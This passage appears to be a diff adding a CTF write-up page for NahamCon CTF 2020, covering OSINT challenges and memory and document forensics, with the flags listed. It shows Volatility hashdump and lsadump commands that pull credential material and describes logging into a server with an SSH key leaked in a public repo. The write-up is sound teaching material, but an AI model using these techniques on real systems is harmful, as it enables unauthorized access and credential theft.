+  <img src="/images/CTF/NAHAMCONCTF2020/timekeeper2.png" />
+</p>
+
+<p>Then I checked the url with wayback machine and the flag was there :)</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/timekeeper3.png" />
+</p>
+
+<p>The flag is: JCTF{the_wayback_machine}</p>
+
+<h2 id="finsta">Finsta</h2>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/finsta0.png" />
+</p>
+
+<p>This time we have to find all social media used by <code class="highlighter-rouge">NahamConTron</code>. There are several OSINT tools that allow you to discover whether an username is taken in the most popular social sites. These tools are called username search engines. <a href="https://namechk.com/">Namechk</a>, <a href="https://knowem.com/">knowem</a> or <a href="https://www.namecheckr.com/">namecheckr</a> are examples of it.</p>
+
+<p>This time I used knowem, even though the title gives us a hint about Instagram. <a href="https://knowem.com/checkusernames.php?u=NahamConTron">https://knowem.com/checkusernames.php?u=NahamConTron</a>.</p>
+
+<p>I found that there is a github user with such name. However, there was a bait file:</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/finsta1.png" />
+</p>
+
+<p>Finally, checking their instagram reveals the flag.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/finsta2.png" />
+</p>
+
+<p>The flag is: flag{i_feel_like_that_was_too_easy}</p>
+
+<h2 id="new-years-resolution">New Years Resolution</h2>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/nyr0.png" />
+</p>
+
+<p>In this challenge we have a domain to inspect. Since there’s nothing running on port 80, the next step would be to check its <code class="highlighter-rouge">whois</code> records.</p>
+
+<p>This time I used <a href="https://centralops.net/co/DomainDossier.aspx">DomainDossier</a> to find its IPs, DNS records and whois record.</p>
+
+<p>The admins hid the flag in the DNS records :) as a sender policy framework entry.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/nyr1.png" />
+</p>
+
+<p>The flag is: flag{next_year_i_wont_use_spf}</p>
+
+<h2 id="tron">Tron</h2>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/tron0.png" />
+</p>
+
+<p>This time it was a bit harder, since we’re given the same username but we must find <em>his server</em>. Upon checking several reverse whois tools, there was no info at all. Thanks to <a href="https://twitter.com/IamKheaBro">kheaBro</a> for giving me a helping hand.</p>
+
+<p>Looking again at the github <a href="https://github.com/nahamcontron">profile</a> we previously found, we noticed the user forked another <a href="https://github.com/NahamConTron/dotfiles">repo</a>.</p>
+
+<p>In the cloned repo, they left a file called <code class="highlighter-rouge">.bash_history</code>. Inspecting it reveals a ssh connection attempt to a given server.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/tron1.png" />
+</p>
+
+<p>Luckily enough, the private key name <code class="highlighter-rouge">id_rsa</code> was also available in the repo.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/tron2.png" />
+</p>
+
+<p>With this private ssh key, we can replicate the connection attempt. And it works :)</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/tron3.png" />
+</p>
+
+<p>The flag is: flag{nahamcontron_is_on_the_grid}</p>
+
+<h1 id="forensics">Forensics</h1>
+<h2 id="microsooft">Microsooft</h2>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/microsooft0.png" />
+</p>
+
+<p>In this challenge a docx file is downloaded. Knowing docx format definitely helps with this one. Docx is just like zip, it’s just a container/wrapper of other files.  These files can be easily identifies and extracted with binwalk.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/microsooft1.png" />
+</p>
+
+<p>Upon extraction, there are several files to read. Since we know the format of the flag, the easiest step is to simply grep and cat each of of them. Fortunately, we find the flag this way while reading <code class="highlighter-rouge">oof.txt</code>.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/microsooft3.png" />
+</p>
+
+<p>The flag is: flag{oof_is_right_why_gfxdata_though}</p>
+
+<h2 id="volatile">Volatile</h2>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/volatile0.png" />
+</p>
+
+<p>The downloaded file in this challenge is pretty big, almost 460MB. It is a memory dump and, as the title suggests, we have to use volatility in order to inspect it.</p>
+
+<p>There are several resources to learn and understand volatility but the one I found most useful is <a href="https://medium.com/hackstreetboys/hsb-presents-otterctf-2018-memory-forensics-write-up-c3b9e372c36c">this one</a>.</p>
+
+<p>First, I’m interested in what image it is and what profile do I have to use.</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/volatile1.png" />
+</p>
+
+<p>It’s a win7 service pack 1 memory dump, so the profile I’ll be using is one of the 4 recommended by volatilty.</p>
+
+<p>After retrieving several pieces of information about the system like:</p>
+<div class="highlighter-rouge"><div class="highlight"><pre class="highlight"><code>volatility -f memdump.raw --profile=Win7SP1x86_23418 hashdump
+volatility -f memdump.raw --profile=Win7SP1x86_23418 hivelist
+volatility -f memdump.raw --profile=Win7SP1x86_23418 lsadump
+volatility -f memdump.raw --profile=Win7SP1x86_23418 netscan
+volatility -f memdump.raw --profile=Win7SP1x86_23418 compname
+volatility -f memdump.raw --profile=Win7SP1x86_23418 clipboard
+...
+</code></pre></div></div>
+<p>Nothing interesting was found. The flag was finally found in the cmd history. It was echoed :)</p>
+
+<p align="center">
+  <img src="/images/CTF/NAHAMCONCTF2020/volatile2.png" />
+</p>
+
+<p>The flag is: JCTF{nice_volatility_tricks_bro}</p>
+
+
+
+        
+          <div id="disqus_thread"></div>
+  <script type="text/javascript">
+    var disqus_config = function () {
+      // Here is an example,
+      // this.page.url = "https://poanchen.github.io/blog/2017/07/27/how-to-add-disqus-to-your-jekyll-site";
+      this.page.url = "http://localhost:4000/ctfwriteups/NAHAMCONCTF2020/index.html";
+      this.page.identifier = "/ctfwriteups/NAHAMCONCTF2020/index.html";
+    };
+
+
+    (function() { // DON'T EDIT BELOW THIS LINE
+      var d = document, s = d.createElement('script');
+        s.src = 'https://razvioverflow.disqus.com/embed.js';
+      s.setAttribute('data-timestamp', +new Date());
+      (d.head || d.body).appendChild(s);
+    })();
+  </script>
+  <noscript>
+    Please enable JavaScript to view the <a href="https://disqus.com/?ref_noscript">comments powered by Disqus.</a>
+  </noscript>
+        
+      </section>
+    </div>
+  </body>
+</html>
